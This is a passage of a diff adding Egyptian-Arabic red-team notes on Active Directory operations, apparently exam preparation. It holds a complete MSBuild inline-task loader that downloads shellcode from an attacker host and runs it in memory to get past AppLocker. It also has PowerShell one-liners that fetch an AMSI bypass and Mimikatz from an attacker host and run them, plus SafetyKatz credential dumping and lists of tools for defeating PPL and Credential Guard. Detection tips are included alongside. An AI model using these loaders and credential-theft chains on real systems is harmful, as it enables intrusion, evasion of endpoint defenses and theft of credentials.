+<h3 id="AD-Operational-Tips-s15">6.7 تخطّي AppLocker / Application Whitelisting <a class="anchor" href="#AD-Operational-Tips-s15" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/api0cradle/UltimateAppLockerByPassList"><svg aria-hidden="true"><use href="#i-git"/></svg>api0cradle/UltimateAppLockerByPassList</a>
+<a class="tool" dir="ltr" href="https://github.com/o1mate/AppLocker-Bypass"><svg aria-hidden="true"><use href="#i-git"/></svg>o1mate/AppLocker-Bypass</a></p>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> AppLocker (و WDAC) بيمنعوا تشغيل executables/scripts مش معتمدين‏.‏ التخطّي = تشغّل الكود من خلال <strong>binary موقّع من مايكروسوفت (LOLBAS)</strong> مسموح بيه أصلًا‏،‏ فمايتفحصش كـ EXE/DLL بتاعك‏.‏ أشهر طريقة = <strong>MSBuild</strong>‏:‏ بيكمبايل ويشغّل C# <strong>inline</strong> من ملف <code>.csproj</code> من غير ما ينزّل EXE على القرص (MITRE <strong>T1127.001</strong>)‏.‏</p>
+<h4 id="AD-Operational-Tips-s16">MSBuild inline task (الـ <code>Bypass.csproj</code> بتاع الإكزام) <a class="anchor" href="#AD-Operational-Tips-s16" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>&lt;!-- يتشغّل بـ:  C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe Bypass.csproj
+     بدّل PayloadUrl بالـ shellcode URL بتاعك (مثلًا من Metasploit / Cobalt Strike / donut) --&gt;
+&lt;Project ToolsVersion=&quot;4.0&quot; xmlns=&quot;http://schemas.microsoft.com/developer/msbuild/2003&quot;&gt;
+  &lt;Target Name=&quot;MSBuild&quot;&gt;
+    &lt;MSBuildTest/&gt;
+  &lt;/Target&gt;
+
+  &lt;UsingTask TaskName=&quot;MSBuildTest&quot;
+             TaskFactory=&quot;CodeTaskFactory&quot;
+             AssemblyFile=&quot;C:\Windows\Microsoft.Net\Framework64\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll&quot;&gt;
+    &lt;ParameterGroup /&gt;
+    &lt;Task&gt;
+      &lt;Code Type=&quot;Class&quot; Language=&quot;cs&quot;&gt;
+        &lt;![CDATA[
+        using System;
+        using System.Net;
+        using System.Runtime.InteropServices;
+        using Microsoft.Build.Framework;
+        using Microsoft.Build.Utilities;
+
+        public class MSBuildTest : Task, ITask
+        {
+            private const string PayloadUrl = &quot;http://&lt;attacker IP&gt;:80/download/file.bin&quot;;
+
+            public override bool Execute()
+            {
+                try
+                {
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Downloading payload from &quot; + PayloadUrl);
+
+                    byte[] shellcode;
+                    using (var client = new WebClient())
+                    {
+                        shellcode = client.DownloadData(PayloadUrl);
+                    }
+
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Payload size: &quot; + shellcode.Length + &quot; bytes&quot;);
+
+                    IntPtr hKernel = LoadLibrary(&quot;kernel32.dll&quot;);
+                    if (hKernel == IntPtr.Zero) { Log.LogError(&quot;[-] LoadLibrary failed&quot;); return false; }
+
+                    IntPtr pVirtualAlloc  = GetProcAddress(hKernel, &quot;VirtualAlloc&quot;);
+                    IntPtr pCreateThread  = GetProcAddress(hKernel, &quot;CreateThread&quot;);
+                    IntPtr pWaitForSingle = GetProcAddress(hKernel, &quot;WaitForSingleObject&quot;);
+
+                    if (pVirtualAlloc == IntPtr.Zero || pCreateThread == IntPtr.Zero || pWaitForSingle == IntPtr.Zero)
+                    {
+                        Log.LogError(&quot;[-] Failed to resolve API addresses&quot;);
+                        return false;
+                    }
+
+                    var VirtualAlloc = Marshal.GetDelegateForFunctionPointer&lt;AllocateVirtualMemoryDelegate&gt;(pVirtualAlloc);
+                    var CreateThread = Marshal.GetDelegateForFunctionPointer&lt;CreateThreadDelegate&gt;(pCreateThread);
+                    var WaitForSingleObject = Marshal.GetDelegateForFunctionPointer&lt;WaitForSingleObjectDelegate&gt;(pWaitForSingle);
+
+                    IntPtr hMemory = VirtualAlloc(
+                        IntPtr.Zero,
+                        (uint)shellcode.Length,
+                        0x00001000 | 0x00002000,   // MEM_COMMIT | MEM_RESERVE
+                        0x40);                      // PAGE_EXECUTE_READWRITE
+
+                    if (hMemory == IntPtr.Zero) { Log.LogError(&quot;[-] VirtualAlloc failed&quot;); return false; }
+
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Memory allocated at 0x&quot; + hMemory.ToString(&quot;X&quot;));
+                    Marshal.Copy(shellcode, 0, hMemory, shellcode.Length);
+
+                    IntPtr hThread = CreateThread(IntPtr.Zero, 0, hMemory, IntPtr.Zero, 0, IntPtr.Zero);
+                    if (hThread == IntPtr.Zero) { Log.LogError(&quot;[-] CreateThread failed&quot;); return false; }
+
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Thread started, waiting...&quot;);
+                    WaitForSingleObject(hThread, 0xFFFFFFFF);   // INFINITE
+                    Log.LogMessage(MessageImportance.High, &quot;[+] Thread finished&quot;);
+
+                    return true;
+                }
+                catch (Exception ex)
+                {
+                    Log.LogError(&quot;[-] Exception: &quot; + ex.ToString());
+                    return false;
+                }
+            }
+
+            [DllImport(&quot;kernel32&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+            private static extern IntPtr LoadLibrary([MarshalAs(UnmanagedType.LPStr)] string lpFileName);
+
+            [DllImport(&quot;kernel32&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+            private static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+
+            [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+            private delegate IntPtr AllocateVirtualMemoryDelegate(
+                IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+            [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+            private delegate IntPtr CreateThreadDelegate(
+                IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress,
+                IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
+
+            [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+            private delegate uint WaitForSingleObjectDelegate(IntPtr hHandle, uint dwMilliseconds);
+        }
+        ]]&gt;
+      &lt;/Code&gt;
+    &lt;/Task&gt;
+  &lt;/UsingTask&gt;
+&lt;/Project&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><code>MSBuild.exe</code> <strong>موقّع من مايكروسوفت</strong> وفي أغلب الـ AppLocker policies مسموح بيه (مسار Windows) ‏←‏ بيكمبايل الـ <code>CodeTaskFactory</code> C# في الذاكرة ويشغّله ‏←‏ الكود بتاعك اشتغل <strong>من غير EXE/DLL على القرص</strong>‏.‏</li>
+<li>الـ C# نفسه بيعمل <strong>classic shellcode injection</strong>‏:‏ <code>VirtualAlloc</code> بـ RWX (<code>0x40</code>) ‏←‏ <code>Marshal.Copy</code> للـ shellcode ‏←‏ <code>CreateThread</code>‏.‏ الـ shellcode بييجي من ويب سيرفرك (<code>&lt;attacker IP&gt;</code>)‏.‏</li>
+<li>بديل بـ <code>AddInProcess32</code> / <code>InstallUtil</code> / <code>regsvr32</code> / <code>mshta</code> — كلها في <strong>UltimateAppLockerByPassList</strong>‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> <code>MSBuild.exe</code> اللي بيفتح network connection أو بيطلّع child غريب = سلوك مراقَب في أي EDR‏؛‏ و RWX allocation + CreateThread من أشهر تواقيع الـ injection‏.‏</p>
+<p class="k k-defend"><strong>الكشف‏:‏</strong> راقب <code>MSBuild.exe</code> اللي اتشغّل من مسار/parent غير معتاد‏،‏ واللي بيعمل اتصالات شبكة‏؛‏ فعّل AppLocker في <strong>Enforce</strong> على الـ DLLs كمان مش الـ EXEs بس‏؛‏ و WDAC أصعب في التخطّي من AppLocker‏.‏</p>
+<h2 id="AD-Operational-Tips-s17"><span class="num">7‏.‏</span> تجميع Credentials سريعًا <a class="anchor" href="#AD-Operational-Tips-s17" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SafetyKatz"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SafetyKatz</a>
+<a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">لو الـ AV شغّال ومش عارف تنزّل loader: AMSI bypass <i>→</i> mimikatz في الذاكرة <i>→</i> ekeys</bdi></span>
+$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://&lt;attacker IP&gt;:8008/amsibypass.txt',$false);$h.send();iex $h.responseText
+$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://&lt;attacker IP&gt;:8008/Invoke-Mimi.ps1',$false);$h.send();iex $h.responseText
+Invoke-Mimi -Command '&quot;sekurlsa::ekeys&quot;'
+
+<span class="c"># <bdi dir="ltr">SafetyKatz – secrets + elevate</bdi></span>
+SafetyKatz.exe &quot;privilege::debug&quot; &quot;token::elevate&quot; &quot;lsadump::secrets&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ flow الأول بيجيب الـ AMSI bypass و mimikatz كـ <strong>text من ويب سيرفر</strong> وينفّذهم في الذاكرة (<code>iex</code>) من غير ما يكتب EXE ‏←‏ بيعدّي الـ AV اللي بيفحص الملفات على القرص‏.‏ تفاصيل الـ dumping الكاملة (LSASS‏،‏ comsvcs‏،‏ ekeys‏،‏ DCSync‏،‏ PtH‏،‏ PtT) في <strong>نوتة Lateral Movement</strong> قسم 5 و 6‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> أي لمس للـ LSASS بيترصد (Event 10 / EDR)‏.‏ <code>lsadump::secrets</code> محتاج SYSTEM‏.‏</p>
+<h2 id="AD-Operational-Tips-s18"><span class="num">8‏.‏</span> صلاحيات وحسابات <a class="anchor" href="#AD-Operational-Tips-s18" aria-label="لينك القسم ده">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">ضيف يوزر دومين لجروب الـ Administrators المحلي</bdi></span>
+net localgroup Administrators &lt;DOMAIN\username&gt; /add
+
+<span class="c"># <bdi dir="rtl">ضيف يوزر لجروب دومين</bdi></span>
+net group &quot;Domain Group&quot; &lt;DomainUser&gt; /add /domain
+
+<span class="c"># <bdi dir="rtl">فيه certificates في مخزن اليوزر؟</bdi></span>
+certutil -store My</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li><code>net localgroup Administrators</code> بيدّي local admin على الجهاز اللي إنت عليه (مفيد بعد ما تكسب صلاحية)‏.‏</li>
+<li class="k k-tip"><strong>ملاحظة ACL مهمة‏:‏</strong> لو نقلت يوزر لـ <strong>OU</strong> إنت عندك عليها <strong>GenericAll / GenericWrite</strong>‏،‏ بتورث نفس الصلاحية على اليوزر ده ‏←‏ تقدر تعمل عليه Shadow Creds / targeted Kerberoast / reset password‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> تعديل عضوية الجروبات بيتسجّل (4732 / 4728)‏.‏</p>
+<h2 id="AD-Operational-Tips-s19"><span class="num">9‏.‏</span> PowerShell Remoting لـ IP (TrustedHosts) <a class="anchor" href="#AD-Operational-Tips-s19" aria-label="لينك القسم ده">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">عشان تعمل PSRemoting لـ IP (مش اسم)، عدّل TrustedHosts</bdi></span>
+Set-Item WSMan:\localhost\Client\TrustedHosts * -Force
+Enter-PSSession &lt;IP&gt; -Authentication NegotiateWithImplicitCredential</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ Kerberos محتاج اسم (SPN)‏،‏ فلو هتتصل بـ <strong>IP</strong> لازم NTLM/Negotiate ‏←‏ لازم الهدف يكون في TrustedHosts‏.‏ بيفيد في الـ PAM trust لما تدخل الـ production بالـ IP‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> بتغيّر إعداد على جهازك إنت (مش الهدف)‏.‏</p>
+<h2 id="AD-Operational-Tips-s20"><span class="num">10‏.‏</span> إيجاد ملفات JEA / تذاكر / أدوات <a class="anchor" href="#AD-Operational-Tips-s20" aria-label="لينك القسم ده">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">ملفات JEA config (Just Enough Administration) – ممكن فيها endpoints بصلاحيات</bdi></span>
+Get-ChildItem -Path C:\ -Recurse -Force -Include *.pssc,*.psrc -ErrorAction SilentlyContinue | Select-Object FullName,Length,LastWriteTime</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> ملفات <code>.pssc</code> (session config) و <code>.psrc</code> (role capability) بتعرّف الـ JEA endpoints‏؛‏ قراءتها بتوريك أنهي commands/roles متاحة وممكن تستغلها للـ escalation‏.‏</p>
+<h2 id="AD-Operational-Tips-s21">مراجع وأدوات التخطّي (Bypass Tooling) <a class="anchor" href="#AD-Operational-Tips-s21" aria-label="لينك القسم ده">#</a></h2>
+<blockquote>
+<p>أدوات متخصّصة بتتحدّث باستمرار — التفاصيل العملية للـ LSASS dumping تحت الحماية (PPL / Credential Guard / MDI) في نوتة <strong>Lateral Movement</strong> قسم 5‏.‏</p>
+</blockquote>
+<ul>
+<li><strong>AppLocker / WDAC‏:‏</strong> <a href="https://github.com/api0cradle/UltimateAppLockerByPassList">UltimateAppLockerByPassList</a> · <a href="https://github.com/o1mate/AppLocker-Bypass">AppLocker-Bypass</a></li>
+<li><strong>PPL (Protected Process Light)‏:‏</strong> <a href="https://github.com/tastypepperoni/PPLBlade">PPLBlade</a> · <a href="https://github.com/R41N3RZUF477/PPLwindow">PPLwindow</a> · <a href="https://github.com/TwoSevenOneT/WSASS">WSASS</a> · <a href="https://unit42.paloaltonetworks.com/bypassing-windows-ppl-pplhost/">Unit42 – Bypassing PPL</a></li>
+<li><strong>Credential Guard‏:‏</strong> <a href="https://github.com/wh0amitz/BypassCredGuard">BypassCredGuard</a> · <a href="https://github.com/ricardojoserf/NativeBypassCredGuard">NativeBypassCredGuard</a></li>
+<li><strong>LSASS dump / injection‏:‏</strong> <a href="https://github.com/fortra/nanodump">nanodump</a> · <a href="https://github.com/TheWover/donut">donut</a></li>
+<li><strong>Browser credentials‏:‏</strong> <a href="https://github.com/moonD4rk/HackBrowserData">HackBrowserData</a></li>
+<li><strong>EDR recon‏:‏</strong> <a href="https://github.com/PwnDexter/Invoke-EDRChecker">Invoke-EDRChecker</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><a rel="prev" href="AD-Trusts-Cross-Forest.html"><span>اللي قبلها</span><b dir="ltr">Trusts and Cross-Forest</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
